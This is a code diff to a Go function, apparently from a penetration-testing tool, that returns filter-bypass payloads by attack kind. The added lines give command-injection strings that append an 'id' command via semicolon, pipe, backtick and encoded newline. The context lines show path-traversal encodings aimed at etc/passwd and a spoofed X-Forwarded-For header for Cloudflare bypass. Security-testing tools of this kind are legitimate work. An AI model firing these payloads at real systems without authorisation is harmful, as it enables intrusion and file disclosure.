@@ -42,6 +42,14 @@ func BypassVariants(kind string) []BypassVariant {
 			{Kind: "traversal", Technique: "utf8-overlong", Payload: "..%c0%af..%c0%afetc/passwd"},
 			{Kind: "traversal", Technique: "overlong-and-waf-encoding", Payload: "%2e%2e%2f%2e%2e%2fetc%2fpasswd"},
 		}
+	case "command_injection", "command-injection", "rce", "cmdi":
+		base := "; id"
+		return []BypassVariant{
+			{Kind: "command_injection", Technique: "semicolon-id", Payload: base},
+			{Kind: "command_injection", Technique: "pipe-id", Payload: "| id"},
+			{Kind: "command_injection", Technique: "backtick", Payload: "`id`"},
+			{Kind: "command_injection", Technique: "newline", Payload: "%0aid"},
+		}
 	case "cloudflare", "cf":
 		return []BypassVariant{
 			{Kind: "cloudflare", Technique: "origin-ip-header", Payload: "X-Forwarded-For: 127.0.0.1", Cloudflare: true},
